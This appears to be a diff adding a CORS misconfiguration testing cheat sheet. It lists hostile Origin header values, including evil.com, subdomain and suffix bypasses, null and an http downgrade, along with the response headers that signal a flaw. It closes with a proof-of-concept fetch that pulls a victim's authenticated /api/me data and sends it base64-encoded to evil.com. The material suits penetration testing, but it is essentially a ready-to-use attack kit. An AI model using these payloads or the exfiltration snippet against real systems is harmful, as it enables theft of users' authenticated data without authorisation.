@@ -1,0 +1,17 @@
+# CORS Misconfiguration — test which Origins the server trusts. Watch the Access-Control-Allow-Origin / -Credentials response headers.
+# --- Set each as the request Origin header and inspect the ACAO reply ---
+Origin: https://evil.com
+# reflects arbitrary origin -> any site can read responses
+Origin: https://TARGET.evil.com
+# prefix/suffix match bug (trusts *.target or target.*)
+Origin: https://evil-TARGET.com
+Origin: https://TARGETevil.com
+# null origin (sandboxed iframe, file://, redirects)
+Origin: null
+# scheme downgrade
+Origin: http://TARGET
+# --- The dangerous combo to look for in the response ---
+# Access-Control-Allow-Origin: https://evil.com
+# Access-Control-Allow-Credentials: true
+# => attacker page can read authenticated responses. PoC:
+# fetch('https://TARGET/api/me',{credentials:'include'}).then(r=>r.text()).then(t=>fetch('https://evil.com/?'+btoa(t)))
